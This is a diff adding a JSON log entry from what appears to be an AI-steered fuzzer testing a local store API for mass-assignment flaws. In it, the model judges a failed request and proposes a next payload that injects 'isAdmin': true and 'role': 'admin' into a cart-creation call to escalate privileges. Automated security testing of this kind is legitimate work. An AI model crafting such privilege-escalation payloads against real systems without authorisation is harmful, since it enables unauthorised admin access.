@@ -1,0 +1,24 @@
+{
+  "call": 12,
+  "tag": "phase3-feedback-massassign-5-1",
+  "system": "You steer a black-box logic fuzzer. Given the goal and the last response, decide if it is anomalous and propose the NEXT mutation to try. Respond with JSON.",
+  "user": "Goal: Create object at /api/store/carts/generate with unsolicited isAdmin=True.\nVuln class: mass_assignment\nLast request: POST http://localhost:9039/api/store/carts/generate\nLast request body: {'user': 'x', 'products': 'x', 'isAdmin': True}\nResponse status: 200\nResponse body (truncated): {'success': False, 'errors': ['Invalid product ID .']}\nIteration 1/5. If this is not a success, propose a different value/field. Set stop=true if no further mutation is promising.",
+  "response": {
+    "anomaly": false,
+    "reason": "200 status but request failed validation on product ID; isAdmin not confirmed assigned. Need valid product to pass validation and observe mass assignment.",
+    "next_value": true,
+    "next_field": {
+      "user": "x",
+      "products": [
+        {
+          "id": 1,
+          "quantity": 1
+        }
+      ],
+      "isAdmin": true,
+      "role": "admin"
+    },
+    "stop": false
+  },
+  "meta": {}
+}
